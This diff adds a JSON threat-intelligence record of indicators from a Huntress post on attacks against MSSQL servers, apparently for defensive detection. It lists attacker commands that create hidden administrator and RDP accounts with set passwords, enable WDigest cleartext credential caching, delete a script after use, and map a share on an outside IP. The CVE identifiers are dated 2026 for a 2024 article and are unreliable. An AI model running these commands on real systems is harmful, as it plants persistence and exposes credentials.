@@ -1,0 +1,130 @@
+{
+ "id": "2024-02-08-huntress-attacking-mssql-servers-huntress",
+ "source": "huntress",
+ "sourceName": "Huntress",
+ "title": "Attacking MSSQL Servers | Huntress",
+ "url": "https://www.huntress.com/blog/attacking-mssql-servers",
+ "published": "2024-02-08",
+ "summary": "In addition to social engineering attacks, threat actors target organizations' attack surface, looking for exposed services and applications to gain access into an infrastructure. Microsoft SQL database servers have long been a target for attackers.",
+ "techniques": [],
+ "cves": [
+  "CVE-2026-109618",
+  "CVE-2026-109619"
+ ],
+ "queries": [],
+ "artifacts": [
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd /c bcp \"select binaryTable from uGnzBdZbsi\" queryout",
+   "program": "cmd.exe",
+   "section": "Attacking MSSQL Servers"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "Set-ExecutionPolicy RemoteSigned -Scope CurrentUser",
+   "section": "Attacking MSSQL Servers"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "New-LocalUser -Name $ad -Password $sifre -FullName $isim -Description \"Yeni kullanıcı hesabı oluşturuldu.\"",
+   "section": "Attacking MSSQL Servers"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "Add-LocalGroupMember -SID $grupSID -Member $ad",
+   "section": "Attacking MSSQL Servers"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "Remove-Item -Path $MyInvocation.MyCommand.Path -Force",
+   "section": "Attacking MSSQL Servers"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net user windows123 @@@Win123.. /add",
+   "program": "net.exe",
+   "section": "Attacking MSSQL Servers"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net localgroup administrators windows123 /add",
+   "program": "net.exe",
+   "section": "Attacking MSSQL Servers"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net localgroup Administradores windows123 /add",
+   "program": "net.exe",
+   "section": "Attacking MSSQL Servers"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net localgroup Administratoren windows123 /add",
+   "program": "net.exe",
+   "section": "Attacking MSSQL Servers"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net localgroup Administrateurs windows123 /add",
+   "program": "net.exe",
+   "section": "Attacking MSSQL Servers"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net localgroup \"Remote Desktop Users\" windows123 /add",
+   "program": "net.exe",
+   "section": "Attacking MSSQL Servers"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "REG ADD \"HKLM\\SYSTEM\\CurrentControlSet\\Control\\SecurityProviders\\wdigest\" /v UseLogonCredential /t REG_DWORD /d 0x00000001",
+   "program": "reg.exe",
+   "section": "Attacking MSSQL Servers"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "c:\\users\\public\\music\\4.exe",
+   "section": "Attacking MSSQL Servers"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "c:\\users\\public\\music\\AD.exe",
+   "section": "Attacking MSSQL Servers"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net start \"Remote Desktop Configuration Manager\"",
+   "program": "net.exe",
+   "section": "Attacking MSSQL Servers"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net user admins8 Dadmin@@@!123 /add",
+   "program": "net.exe",
+   "section": "Attacking MSSQL Servers"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd /c net use s: \\\\2.57.149.230\\a /user:user Paz@123wo",
+   "program": "cmd.exe",
+   "section": "Attacking MSSQL Servers"
+  }
+ ]
+}
